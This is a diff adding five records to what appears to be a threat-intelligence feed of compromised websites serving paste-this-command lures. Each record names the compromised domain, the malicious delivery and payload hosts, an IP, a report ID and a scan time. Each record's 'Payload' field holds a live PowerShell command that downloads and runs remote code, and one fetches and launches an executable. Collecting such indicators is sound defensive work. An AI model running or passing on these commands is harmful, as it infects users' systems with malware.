@@ -1,5 +1,139 @@
 [
   {
+    "UrlDomain": "leandrolelisadv.com.br",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/f4770c7669b070db"
+    ],
+    "IP": [
+      "186.234.81.9"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29934873",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29934873",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/f4770c7669b070db'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/f4770c7669b070db"
+    ],
+    "ReportId": "cmx432rtj0cpw0oml2j1puney",
+    "ScannedAt": "2026-12-01T02:34:19.925000+00:00"
+  },
+  {
+    "UrlDomain": "www.amazonasdireito.com.br",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "172.67.196.122"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmx42sqse0cf40omlkoxaiu2g",
+    "ScannedAt": "2026-12-01T02:26:31.996000+00:00"
+  },
+  {
+    "UrlDomain": "bizsyncgenius.at",
+    "DeliveryUrl": [
+      "waysmakeyourlifebetter.com",
+      "goodpersonofourcentury.com",
+      "besthappyfamily.com",
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/3202228762697ac1"
+    ],
+    "IP": [
+      "74.208.167.137"
+    ],
+    "Related": [
+      {
+        "Value": "https://waysmakeyourlifebetter.com/get_script",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://prism-nuon-n56nq.pro/t.js?site=280e25a3745e631dd93d9491db8c6347",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29934852",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/3202228762697ac1'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/3202228762697ac1"
+    ],
+    "ReportId": "cmx42cudk0cc80oml0610u7n8",
+    "ScannedAt": "2026-12-01T02:14:10.164000+00:00"
+  },
+  {
+    "UrlDomain": "marathibaatmi.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/6b8d585fd9ddafb5"
+    ],
+    "IP": [
+      "93.127.179.9"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29934853",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29934853",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/6b8d585fd9ddafb5'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/6b8d585fd9ddafb5"
+    ],
+    "ReportId": "cmx42c9ug0cbk0omls69mz1h5",
+    "ScannedAt": "2026-12-01T02:13:43.528000+00:00"
+  },
+  {
+    "UrlDomain": "www.english-teachers.it",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/d858298da3e97b3f"
+    ],
+    "IP": [
+      "194.163.156.53"
+    ],
+    "Related": [],
+    "Payload": "irm 'codes-veri.beer/d858298da3e97b3f'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/d858298da3e97b3f"
+    ],
+    "ReportId": "cmx42b89a0c9h0omlgc63srz2",
+    "ScannedAt": "2026-12-01T02:12:54.808000+00:00"
+  },
+  {
     "UrlDomain": "oticaconvergencia.com.br",
     "DeliveryUrl": [
       "codes-veri.beer"
